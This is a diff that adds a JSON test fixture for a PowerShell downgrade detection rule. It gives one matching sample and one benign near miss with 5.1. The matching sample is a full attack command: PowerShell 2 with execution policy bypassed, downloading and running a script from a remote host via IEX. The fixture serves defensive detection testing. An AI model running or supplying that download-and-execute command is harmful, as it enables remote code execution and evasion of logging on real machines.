@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "cmdline": "powershell.exe -Version 2 -ExecutionPolicy Bypass -NoProfile -Command \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.1/a.ps1')\""
+  },
+  "non_matching": {
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "cmdline": "powershell.exe -Version 5.1 -NoProfile -Command \"$PSVersionTable.PSVersion\"",
+    "note": "Near miss: the same -Version flag with a non-down-level value (5.1); the boundary is the requested engine version 2, not the flag itself, so pinning a current engine must not fire."
+  }
+}
